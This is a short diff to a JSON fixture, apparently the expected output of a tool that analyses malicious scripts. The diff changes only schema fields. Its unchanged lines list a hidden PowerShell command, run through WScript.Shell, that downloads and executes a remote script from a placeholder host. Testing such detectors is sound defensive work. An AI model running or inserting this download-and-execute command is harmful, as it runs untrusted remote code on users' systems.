@@ -8,7 +8,8 @@
   "commands": [
     "cmd.exe /c powershell -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://example.org/a.ps1')"
   ],
-  "decoded_payloads": 0,
+  "decoded_payloads": [],
+  "artifacts": [],
   "indicators": [
     "command Set o = CreateObject(\"WScript.Shell\")",
     "command WScript.Shell",
@@ -16,5 +17,6 @@
     "command o.Run \"cmd.exe /c powershell -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://example.org/a.ps1')\", 0, False",
     "domain example.org",
     "url http://example.org/a.ps1"
-  ]
+  ],
+  "children": []
 }
